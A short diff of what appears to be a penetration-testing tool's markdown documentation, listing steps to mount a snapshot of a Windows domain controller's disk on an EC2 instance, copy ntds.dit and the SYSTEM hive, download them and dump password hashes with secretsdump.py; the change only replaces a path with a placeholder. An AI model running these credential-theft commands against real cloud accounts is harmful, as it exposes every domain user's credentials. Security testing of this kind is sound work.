@@ -105,9 +105,9 @@ aws ec2 attach-volume –-volume-id volume_id –-instance-id instance_id --devi
 8. Ssh run `"sudo mount /dev/xvdf1 /windows/"`
 9. Ssh run `"sudo cp /windows/Windows/NTDS/ntds.dit /home/ec2-user"`
 10. Ssh run `"sudo cp /windows/Windows/System32/config/SYSTEM /home/ec2-user"`
-11. Ssh run `"sudo chown ec2-user:ec2-user /home/ec2-user/*"`
-12. SFTP get `"/home/ec2-user/SYSTEM ./SYSTEM"`
-13. SFTP get `"/home/ec2-user/ntds.dit ./ntds.dit"`
+11. Ssh run `"sudo chown ec2-user:ec2-user <WORKDIR>/*"`
+12. SFTP get `"<WORKDIR>/SYSTEM ./SYSTEM"`
+13. SFTP get `"<WORKDIR>/ntds.dit ./ntds.dit"`
 14. locally run `"secretsdump.py -system ./SYSTEM -ntds ./ntds.dit local -outputfile secrets'`, expects secretsdump to be on path
 
 ## Access Snapshots
